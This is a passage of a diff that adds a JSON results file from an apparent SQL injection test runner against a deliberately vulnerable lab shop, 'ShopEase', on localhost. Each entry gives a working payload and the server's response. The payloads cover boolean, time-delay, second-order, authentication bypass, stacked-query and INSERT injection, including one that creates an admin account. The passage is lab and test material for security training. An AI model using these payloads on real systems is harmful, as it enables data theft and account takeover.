+        "response": "{\"success\":true,\"count\":0,\"products\":[],\"query\":\"zzz%') AND SUBSTRING(DATABASE(),1,1)='s'-- \"}"
+      },
+      "setup": [],
+      "evidence": "200 in 3ms :: {\"success\":true,\"count\":0,\"products\":[],\"query\":\"zzz%') AND SUBSTRING(DATABASE(),1,1)='s'-- \"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-022",
+      "category": "boolean",
+      "challengeId": "CH-028",
+      "name": "Conditional autocomplete response",
+      "mode": "vulnerable",
+      "endpoint": "/api/search/autocomplete",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "a' AND SUBSTRING(DATABASE(),1,1)='s'-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"suggestions\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 3,
+        "response": "{\"success\":true,\"suggestions\":[{\"id\":47,\"name\":\"Green Tea\",\"slug\":\"green-tea\"}]}"
+      },
+      "setup": [],
+      "evidence": "200 in 3ms :: {\"success\":true,\"suggestions\":[{\"id\":47,\"name\":\"Green Tea\",\"slug\":\"green-tea\"}]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-023",
+      "category": "boolean",
+      "challengeId": "CH-017",
+      "name": "Content difference blind order lookup",
+      "mode": "vulnerable",
+      "endpoint": "/api/orders/track",
+      "method": "GET",
+      "parameter": "order_id",
+      "payload": "1 AND 1=1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"order\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 5,
+        "response": "{\"success\":true,\"order\":{\"id\":1,\"order_number\":\"[object Promise]\",\"status\":\"pending\",\"tracking_number\":null,\"shipped_at\":null,\"delivered_at\":null}}"
+      },
+      "setup": [],
+      "evidence": "200 in 5ms :: {\"success\":true,\"order\":{\"id\":1,\"order_number\":\"[object Promise]\",\"status\":\"pending\",\"tracking_number\":null,\"shipped_at\":null,\"delivered_at\":null}}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-024",
+      "category": "boolean",
+      "challengeId": "CH-023",
+      "name": "Conditional admin filtering",
+      "mode": "vulnerable",
+      "endpoint": "/api/admin/orders",
+      "method": "GET",
+      "parameter": "status",
+      "payload": "pending' OR 1=1-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"orders\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"orders\":[{\"id\":1,\"order_number\":\"[object Promise]\",\"total_amount\":\"100.00\",\"status\":\"pending\",\"created_at\":\"2026-11-26T12:42:32.000Z\"},{\"id\":2,\"order_number\":\"ORD-1795696989560-6300\",\"total_amount\":\"100.00\",\"status\":\"pending\",\"created_at\":\"2026-11-26T12:43:09.000Z\"},{\"id\":3,\"order_number\":\"ORD-1795697290544-4248\",\"total_amount\":\"100.00\",\"status\":\"pending\",\"created_at\":\"2026-11-26T12:48:10.000Z\"},{\"id\":4,\"order_number\":\"ORD-1795697503078-3884\",\"total_amount\":\"100.00\",\"status\":\"pending\",\"created_at\":\"2026-11-26T12:51:43.000Z\"},{\"id\":5,\"order_number\":\"ORD-1795701191866-8760\",\"total_amount\":\"100.00\",\"status\":\"pending\",\"created_at\":\"2026-11-26T13:53:11.000Z\"},{\"id\":6,\"order_number\":\"ORD-1795704514983-3044\",\"total_amount\":\"100.00\",\"status\":\"pending\",\"created_at\":\"2026-11-26T14:4"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"orders\":[{\"id\":1,\"order_number\":\"[object Promise]\",\"total_amount\":\"100.00\",\"status\":\"pending\",\"created_at\":\"2026-11-26T12:42:32.000Z\"},{\"id\":2,\"order_number\":\"ORD-1795696989560-6300\",\"total_amount\":\"100.00\",\"status\":\"pendin",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-025",
+      "category": "boolean",
+      "challengeId": "CH-048",
+      "name": "Role-based query manipulation",
+      "mode": "vulnerable",
+      "endpoint": "/api/admin/users",
+      "method": "GET",
+      "parameter": "search",
+      "payload": "' OR role='admin'-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "admin@shopease.com"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 5,
+        "response": "{\"success\":true,\"users\":[{\"id\":\"1\",\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\",\"role\":\"admin\"},{\"id\":\"2\",\"email\":\"user1@shopease.com\",\"first_name\":\"x\",\"last_name\":\"Doe1\",\"role\":\"admin\"},{\"id\":\"3\",\"email\":\"user2@shopease.com\",\"first_name\":\"Lab\",\"last_name\":\"User\",\"role\":\"customer\"},{\"id\":\"4\",\"email\":\"user3@shopease.com\",\"first_name\":\"Bob\",\"last_name\":\"Johnson1\",\"role\":\"customer\"},{\"id\":\"5\",\"email\":\"user4@shopease.com\",\"first_name\":\"(SELECT DATABASE())\",\"last_name\":\"Lab\",\"role\":\"customer\"},{\"id\":\"6\",\"email\":\"user5@shopease.com\",\"first_name\":\"Charlie\",\"last_name\":\"Davis\",\"role\":\"customer\"},{\"id\":\"7\",\"email\":\"user6@shopease.com\",\"first_name\":\"Eve\",\"last_name\":\"Wilson\",\"role\":\"customer\"},{\"id\":\"8\",\"email\":\"user7@shopease.com\",\"first_name\":\"Frank\",\"last_name\":\"Taylor\",\"role\""
+      },
+      "setup": [],
+      "evidence": "200 in 5ms :: {\"success\":true,\"users\":[{\"id\":\"1\",\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\",\"role\":\"admin\"},{\"id\":\"2\",\"email\":\"user1@shopease.com\",\"first_name\":\"x\",\"last_name\":\"Doe1\",\"role\":\"admin\"},{\"id\":\"3\",\"email\":\"user2@shopease",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-026",
+      "category": "time",
+      "challengeId": "CH-006",
+      "name": "Time-delay based SQLi",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') AND SLEEP(2)-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "minMs": 1800,
+        "maxMs": 3900
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 2007,
+        "response": "{\"success\":true,\"count\":0,\"products\":[],\"query\":\"x%') AND SLEEP(2)-- \"}"
+      },
+      "setup": [],
+      "evidence": "200 in 2007ms :: {\"success\":true,\"count\":0,\"products\":[],\"query\":\"x%') AND SLEEP(2)-- \"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-027",
+      "category": "time",
+      "challengeId": "CH-006",
+      "name": "Conditional time delay (true)",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') AND IF(SUBSTRING(DATABASE(),1,1)='s',SLEEP(2),0)-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "minMs": 1800,
+        "maxMs": 3900
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 2008,
+        "response": "{\"success\":true,\"count\":0,\"products\":[],\"query\":\"x%') AND IF(SUBSTRING(DATABASE(),1,1)='s',SLEEP(2),0)-- \"}"
+      },
+      "setup": [],
+      "evidence": "200 in 2008ms :: {\"success\":true,\"count\":0,\"products\":[],\"query\":\"x%') AND IF(SUBSTRING(DATABASE(),1,1)='s',SLEEP(2),0)-- \"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-028",
+      "category": "time",
+      "challengeId": "CH-006",
+      "name": "Conditional time delay (false)",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') AND IF(SUBSTRING(DATABASE(),1,1)='z',SLEEP(2),0)-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "maxMs": 1500
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 6,
+        "response": "{\"success\":true,\"count\":0,\"products\":[],\"query\":\"x%') AND IF(SUBSTRING(DATABASE(),1,1)='z',SLEEP(2),0)-- \"}"
+      },
+      "setup": [],
+      "evidence": "200 in 6ms :: {\"success\":true,\"count\":0,\"products\":[],\"query\":\"x%') AND IF(SUBSTRING(DATABASE(),1,1)='z',SLEEP(2),0)-- \"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Low"
+    },
+    {
+      "testId": "TC-029",
+      "category": "time",
+      "challengeId": "CH-006",
+      "name": "Query timeout guard is enforced",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') AND SLEEP(9)-- ",
+      "expected": {
+        "status": [
+          500
+        ],
+        "minMs": 3500,
+        "maxMs": 6000,
+        "contains": [
+          "timeout"
+        ]
+      },
+      "actual": {
+        "status": 500,
+        "elapsedMs": 4017,
+        "response": "{\"error\":\"Search failed\",\"dbError\":\"Query exceeded 4000ms lab timeout\"}"
+      },
+      "setup": [],
+      "evidence": "500 in 4017ms :: {\"error\":\"Search failed\",\"dbError\":\"Query exceeded 4000ms lab timeout\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-030",
+      "category": "second-order",
+      "challengeId": "CH-033",
+      "name": "Stored search second-order",
+      "mode": "vulnerable",
+      "endpoint": "/api/search/second-order",
+      "method": "GET",
+      "parameter": "term",
+      "payload": "LabSearch",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"stored\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 8,
+        "response": "{\"success\":true,\"stored\":\"LabSearch\",\"rows\":[],\"query\":\"LabSearch\"}"
+      },
+      "setup": [
+        {
+          "url": "http://127.0.0.1:8002/api/search/save",
+          "status": 400,
+          "ms": 4
+        }
+      ],
+      "evidence": "200 in 8ms :: {\"success\":true,\"stored\":\"LabSearch\",\"rows\":[],\"query\":\"LabSearch\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-031",
+      "category": "second-order",
+      "challengeId": "CH-012",
+      "name": "Profile update second-order",
+      "mode": "vulnerable",
+      "endpoint": "/api/users/profile/second-order",
+      "method": "GET",
+      "parameter": "user_id",
+      "payload": "1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"rows\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 7,
+        "response": "{\"success\":true,\"stored\":\"1\",\"rows\":[{\"id\":1,\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\"}]}"
+      },
+      "setup": [
+        {
+          "url": "http://127.0.0.1:8002/api/users/profile",
+          "status": 400,
+          "ms": 3
+        }
+      ],
+      "evidence": "200 in 7ms :: {\"success\":true,\"stored\":\"1\",\"rows\":[{\"id\":1,\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\"}]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-032",
+      "category": "second-order",
+      "challengeId": "CH-045",
+      "name": "Saved address second-order",
+      "mode": "vulnerable",
+      "endpoint": "/api/addresses/lookup",
+      "method": "GET",
+      "parameter": "label",
+      "payload": "LabCity",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"rows\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 8,
+        "response": "{\"success\":true,\"stored\":\"LabAddress\",\"rows\":[{\"id\":2,\"address_line1\":\"LabAddress\",\"city\":\"LabCity\"}]}"
+      },
+      "setup": [
+        {
+          "url": "http://127.0.0.1:8002/api/addresses",
+          "status": 400,
+          "ms": 3
+        }
+      ],
+      "evidence": "200 in 8ms :: {\"success\":true,\"stored\":\"LabAddress\",\"rows\":[{\"id\":2,\"address_line1\":\"LabAddress\",\"city\":\"LabCity\"}]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-033",
+      "category": "second-order",
+      "challengeId": "CH-046",
+      "name": "Product review second-order",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/reviews/second-order",
+      "method": "GET",
+      "parameter": "review_id",
+      "payload": "1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"rows\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 6,
+        "response": "{\"success\":true,\"stored\":\"Lab review\",\"rows\":[]}"
+      },
+      "setup": [],
+      "evidence": "200 in 6ms :: {\"success\":true,\"stored\":\"Lab review\",\"rows\":[]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-034",
+      "category": "second-order",
+      "challengeId": "CH-047",
+      "name": "Admin audit second-order",
+      "mode": "vulnerable",
+      "endpoint": "/api/admin/second-order",
+      "method": "GET",
+      "parameter": "log_id",
+      "payload": "1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"stored\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 7,
+        "response": "{\"success\":true,\"stored\":\"{}\",\"rows\":[]}"
+      },
+      "setup": [],
+      "evidence": "200 in 7ms :: {\"success\":true,\"stored\":\"{}\",\"rows\":[]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-035",
+      "category": "auth",
+      "challengeId": "CH-041",
+      "name": "Password lookup injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/change-password",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "' OR 1=1-- ",
+        "current_password": "x",
+        "new_password": "x"
+      },
+      "expected": {
+        "status": [
+          401,
+          500
+        ],
+        "contains": [
+          "error"
+        ]
+      },
+      "actual": {
+        "status": 401,
+        "elapsedMs": 74,
+        "response": "{\"error\":\"Invalid current password\"}"
+      },
+      "setup": [],
+      "evidence": "401 in 74ms :: {\"error\":\"Invalid current password\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-036",
+      "category": "auth",
+      "challengeId": "CH-019",
+      "name": "Password reset account lookup",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/password-reset",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "' OR 1=1-- "
+      },
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"message\":\"If that email is registered, a password reset link has been sent\"}"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"message\":\"If that email is registered, a password reset link has been sent\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-037",
+      "category": "auth",
+      "challengeId": "CH-025",
+      "name": "Account lookup REST injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/rest/users",
+      "method": "GET",
+      "parameter": "username",
+      "payload": "a' OR 1=1-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"user\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"user\":{\"id\":1,\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\",\"role\":\"admin\"}}"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"user\":{\"id\":1,\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\",\"role\":\"admin\"}}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-038",
+      "category": "auth",
+      "challengeId": "CH-029",
+      "name": "Cookie session injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/sessions/validate",
+      "method": "GET",
+      "parameter": "session_id",
+      "payload": "x' OR 1=1-- -",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"success\":true"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"session\":{\"id\":\"020e6c633c2b50e0821355114239cc57bc1e656922e3ce3e\",\"user_id\":1,\"last_activity\":\"2026-11-26T18:06:19.000Z\",\"email\":\"admin@shopease.com\",\"first_name\":\"1\"}}"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"session\":{\"id\":\"020e6c633c2b50e0821355114239cc57bc1e656922e3ce3e\",\"user_id\":1,\"last_activity\":\"2026-11-26T18:06:19.000Z\",\"email\":\"admin@shopease.com\",\"first_name\":\"1\"}}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-039",
+      "category": "auth",
+      "challengeId": "CH-001",
+      "name": "Invalid credentials are rejected",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/login",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "sqli-runner@shopease.test",
+        "password": "definitely-wrong"
+      },
+      "expected": {
+        "status": [
+          401
+        ],
+        "contains": [
+          "Invalid credentials"
+        ]
+      },
+      "actual": {
+        "status": 401,
+        "elapsedMs": 75,
+        "response": "{\"error\":\"Invalid credentials\"}"
+      },
+      "setup": [],
+      "evidence": "401 in 75ms :: {\"error\":\"Invalid credentials\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-040",
+      "category": "advanced",
+      "challengeId": "CH-038",
+      "name": "Stacked query execution",
+      "mode": "vulnerable",
+      "endpoint": "/api/admin/operations",
+      "method": "POST",
+      "parameter": "param",
+      "payload": "SELECT DATABASE()",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 5,
+        "response": "{\"success\":true,\"results\":[[{\"1\":1}],[{\"DATABASE()\":\"shopease_lab\"}],[{\"2\":2}]]}"
+      },
+      "setup": [],
+      "evidence": "200 in 5ms :: {\"success\":true,\"results\":[[{\"1\":1}],[{\"DATABASE()\":\"shopease_lab\"}],[{\"2\":2}]]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-041",
+      "category": "advanced",
+      "challengeId": "CH-027",
+      "name": "Nested JSON filter injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/rest/filter",
+      "method": "GET",
+      "parameter": "filters",
+      "payload": "{\"category\":\"1' OR 1=1 OR '1'='1\"}",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"products\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"products\":[{\"id\":1,\"name\":\"Smart Watch Series 8\",\"price\":\"249.99\"},{\"id\":2,\"name\":\"Wireless Headphones\",\"price\":\"129.99\"},{\"id\":3,\"name\":\"Casual Backpack\",\"price\":\"59.99\"},{\"id\":4,\"name\":\"Running Shoes\",\"price\":\"89.99\"},{\"id\":5,\"name\":\"Sunglasses\",\"price\":\"49.99\"},{\"id\":6,\"name\":\"Bluetooth Speaker\",\"price\":\"79.99\"},{\"id\":7,\"name\":\"Wireless Mouse\",\"price\":\"34.99\"},{\"id\":8,\"name\":\"Mechanical Keyboard\",\"price\":\"119.99\"},{\"id\":9,\"name\":\"Coffee Maker\",\"price\":\"99.99\"},{\"id\":10,\"name\":\"Desk Lamp\",\"price\":\"34.99\"},{\"id\":11,\"name\":\"Throw Pillow Set\",\"price\":\"29.99\"},{\"id\":12,\"name\":\"Wall Clock\",\"price\":\"44.99\"},{\"id\":13,\"name\":\"Water Bottle\",\"price\":\"24.99\"},{\"id\":14,\"name\":\"Bed Sheet Set\",\"price\":\"59.99\"},{\"id\":15,\"name\":\"Ceramic Mug Set\",\"price\":\"27.99\"},{\"id\":16,\"name\":\"Indoor "
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"products\":[{\"id\":1,\"name\":\"Smart Watch Series 8\",\"price\":\"249.99\"},{\"id\":2,\"name\":\"Wireless Headphones\",\"price\":\"129.99\"},{\"id\":3,\"name\":\"Casual Backpack\",\"price\":\"59.99\"},{\"id\":4,\"name\":\"Running Shoes\",\"price\":\"89.99\"},{\"i",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-042",
+      "category": "advanced",
+      "challengeId": "CH-037",
+      "name": "Nested subquery injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/rest/filter",
+      "method": "GET",
+      "parameter": "filters",
+      "payload": "{\"brand\":\"x' OR 1=1 OR '1'='1\"}",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"products\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"products\":[{\"id\":1,\"name\":\"Smart Watch Series 8\",\"price\":\"249.99\"},{\"id\":2,\"name\":\"Wireless Headphones\",\"price\":\"129.99\"},{\"id\":3,\"name\":\"Casual Backpack\",\"price\":\"59.99\"},{\"id\":4,\"name\":\"Running Shoes\",\"price\":\"89.99\"},{\"id\":5,\"name\":\"Sunglasses\",\"price\":\"49.99\"},{\"id\":6,\"name\":\"Bluetooth Speaker\",\"price\":\"79.99\"},{\"id\":7,\"name\":\"Wireless Mouse\",\"price\":\"34.99\"},{\"id\":8,\"name\":\"Mechanical Keyboard\",\"price\":\"119.99\"},{\"id\":9,\"name\":\"Coffee Maker\",\"price\":\"99.99\"},{\"id\":10,\"name\":\"Desk Lamp\",\"price\":\"34.99\"},{\"id\":11,\"name\":\"Throw Pillow Set\",\"price\":\"29.99\"},{\"id\":12,\"name\":\"Wall Clock\",\"price\":\"44.99\"},{\"id\":13,\"name\":\"Water Bottle\",\"price\":\"24.99\"},{\"id\":14,\"name\":\"Bed Sheet Set\",\"price\":\"59.99\"},{\"id\":15,\"name\":\"Ceramic Mug Set\",\"price\":\"27.99\"},{\"id\":16,\"name\":\"Indoor "
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"products\":[{\"id\":1,\"name\":\"Smart Watch Series 8\",\"price\":\"249.99\"},{\"id\":2,\"name\":\"Wireless Headphones\",\"price\":\"129.99\"},{\"id\":3,\"name\":\"Casual Backpack\",\"price\":\"59.99\"},{\"id\":4,\"name\":\"Running Shoes\",\"price\":\"89.99\"},{\"i",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-043",
+      "category": "advanced",
+      "challengeId": "CH-049",
+      "name": "GROUP BY injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/group",
+      "method": "GET",
+      "parameter": "field",
+      "payload": "category_id, (SELECT DATABASE())",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"rows\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"rows\":[{\"category_id\":1,\"grouping_value\":\"shopease_lab\",\"total\":8},{\"category_id\":2,\"grouping_value\":\"shopease_lab\",\"total\":8},{\"category_id\":6,\"grouping_value\":\"shopease_lab\",\"total\":6},{\"category_id\":5,\"grouping_value\":\"shopease_lab\",\"total\":6},{\"category_id\":3,\"grouping_value\":\"shopease_lab\",\"total\":6},{\"category_id\":8,\"grouping_value\":\"shopease_lab\",\"total\":6},{\"category_id\":7,\"grouping_value\":\"shopease_lab\",\"total\":6},{\"category_id\":4,\"grouping_value\":\"shopease_lab\",\"total\":5},{\"category_id\":10,\"grouping_value\":\"shopease_lab\",\"total\":4},{\"category_id\":9,\"grouping_value\":\"shopease_lab\",\"total\":4}],\"query\":\"SELECT category_id, (SELECT DATABASE()) AS grouping_value, COUNT(*) AS total\\n               FROM products GROUP BY category_id, (SELECT DATABASE()) ORDER BY total D"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"rows\":[{\"category_id\":1,\"grouping_value\":\"shopease_lab\",\"total\":8},{\"category_id\":2,\"grouping_value\":\"shopease_lab\",\"total\":8},{\"category_id\":6,\"grouping_value\":\"shopease_lab\",\"total\":6},{\"category_id\":5,\"grouping_value\":\"s",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-044",
+      "category": "advanced",
+      "challengeId": "CH-034",
+      "name": "LIKE-based SQLi",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x' OR '1'='1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"count\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"count\":1,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Assorted chocolate box for gifting.\",\"price\":\"14.99\",\"category_id\":8,\"brand\":\"CocoaPure\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26T10:36:21.000Z\"}],\"query\":\"x' OR '1'='1\"}"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"count\":1,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\"",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-045",
+      "category": "advanced",
+      "challengeId": "CH-002",
+      "name": "INSERT-based SQLi",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/register",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "insert2{{now}}@lab.test', '$2a$10$ObBB4i6G9PhVAIZZS8E1veRMSr2cmgy9BWDSJzEAEvsqMkLd6JcR.', 'Lab', 'User', 'admin', TRUE, TRUE)-- ",
+        "password": "x",
+        "first_name": "SQLi",
+        "last_name": "Lab"
+      },
+      "expected": {
+        "status": [
+          201
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 201,
+        "elapsedMs": 69,
+        "response": "{\"success\":true,\"message\":\"User registered successfully\"}"
+      },
+      "setup": [],
+      "evidence": "201 in 69ms :: {\"success\":true,\"message\":\"User registered successfully\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-046",
+      "category": "advanced",
+      "challengeId": "CH-012",
+      "name": "UPDATE-based SQLi",
+      "mode": "vulnerable",
+      "endpoint": "/api/users/profile",
+      "method": "PUT",
+      "parameter": "first_name",
+      "payload": {
+        "user_id": 1,
+        "first_name": "1' OR 1=1-- ",
+        "last_name": "Lab",
+        "phone": "1"
+      },
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"message\":\"Profile updated successfully\"}"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"message\":\"Profile updated successfully\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-047",
+      "category": "advanced",
+      "challengeId": "CH-050",
+      "name": "DELETE-based SQLi",
+      "mode": "vulnerable",
+      "endpoint": "/api/cart/remove",
+      "method": "POST",
+      "parameter": "product_id",
+      "payload": {
+        "sessionId": "shopease-frontend",
+        "product_id": "1 OR 1=1"
+      },
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"removed\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 6,
+        "response": "{\"success\":true,\"removed\":0}"
+      },
+      "setup": [],
+      "evidence": "200 in 6ms :: {\"success\":true,\"removed\":0}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-048",
+      "category": "advanced",
+      "challengeId": "CH-016",
+      "name": "Checkout INSERT injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/checkout",
+      "method": "POST",
+      "parameter": "total_amount",
+      "payload": {
+        "billing_address": {
+          "email": "admin@shopease.com",
+          "total": "100",
+          "discount": "0",
+          "shipping": "0",
+          "tax": "0",
+          "first_name": "Lab",
+          "last_name": "User",
+          "address_line1": "LabAddress"
+        },
+        "payment_method": "card",
+        "coupon_code": "WELCOME10' OR 1=1/*"
+      },
+      "expected": {
+        "status": [
+          500
+        ],
+        "contains": [
+          "error"
+        ]
+      },
+      "actual": {
+        "status": 500,
+        "elapsedMs": 4,
+        "response": "{\"error\":\"Checkout failed\"}"
+      },
+      "setup": [],
+      "evidence": "500 in 4ms :: {\"error\":\"Checkout failed\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-049",
+      "category": "database-specific",
+      "challengeId": "CH-040",
+      "name": "MySQL comment syntax",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/details",
+      "method": "GET",
+      "parameter": "id",
+      "payload": "1' OR 1=1-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"product\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 7,
